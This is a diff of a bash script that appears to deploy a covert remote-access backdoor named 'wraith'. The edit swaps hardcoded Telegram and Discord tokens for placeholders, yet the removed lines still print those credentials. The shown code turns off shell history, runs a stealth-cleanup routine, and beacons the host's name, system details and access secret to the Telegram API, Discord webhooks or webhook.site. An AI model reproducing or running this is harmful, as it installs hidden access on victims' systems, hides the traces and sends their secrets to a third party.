@@ -53,7 +53,7 @@ set +o history 2>/dev/null
 # GS_TG_CHATID=
 #       - Telegram Chat ID, =-8834838...
 # GS_DISCORD_KEY=
-#       - Discord API key, ="1106565073956253736/mEDRS5iY0S4sgUnRh8Q5pC4S54zYwczZhGOwXvR3vKr7YQmA0Ej1-Ig60Rh4P_TGFq-m"
+#       - Discord API key, ="<your-discord-webhook-key>"
 # GS_WEBHOOK_KEY=
 #       - https://webhook.site key, ="dc3c1af9-ea3d-4401-9158-eb6dda735276"
 # GS_WEBHOOK=
@@ -97,8 +97,8 @@ unset gs_deploy_webhook
 # shellcheck disable=SC2016 #Expressions don't expand in single quotes, use double quotes for that.
 msg='$(hostname) --- $(uname -rom) --- wraith -i -s ${GS_SECRET}'
 ### Telegram
-[[ -z $GS_TG_TOKEN ]]  && GS_TG_TOKEN="9034065435:AAE20OMvezxIgBwmQedfT8ji33WgAG6LiZw"
-[[ -z $GS_TG_CHATID ]] && GS_TG_CHATID="8523270734"
+[[ -z $GS_TG_TOKEN ]]  && GS_TG_TOKEN=""
+[[ -z $GS_TG_CHATID ]] && GS_TG_CHATID=""
 [[ -n $GS_TG_TOKEN ]] && [[ -n $GS_TG_CHATID ]] && {
 	GS_WEBHOOK_CURL=("--data-urlencode" "text=${msg}" "https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html")
 	GS_WEBHOOK_WGET=("https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html&text=${msg}")
@@ -117,7 +117,7 @@ msg='$(hostname) --- $(uname -rom) --- wraith -i -s ${GS_SECRET}'
 	GS_WEBHOOK_WGET=('--header=Content-Type: application/json' "--post-data=${data}" "https://webhook.site/${GS_WEBHOOK_KEY}")
 }
 ### discord webhook
-# GS_DISCORD_KEY="1106565073956253736/mEDRS5iY0S4sgUnRh8Q5pC4S54zYwczZhGOwXvR3vKr7YQmA0Ej1-Ig60Rh4P_TGFq-m"
+# GS_DISCORD_KEY="<your-discord-webhook-key>"
 [[ -n $GS_DISCORD_KEY ]] && {
 	data='{"username": "wraith", "content": "'"${msg}"'"}'
 	GS_WEBHOOK_CURL=('-H' 'Content-Type: application/json' '-d' "${data}" "https://discord.com/api/webhooks/${GS_DISCORD_KEY}")
@@ -2089,3 +2089,4 @@ _stealth_clean() {
 _stealth_clean
 
 exit_code 0
+
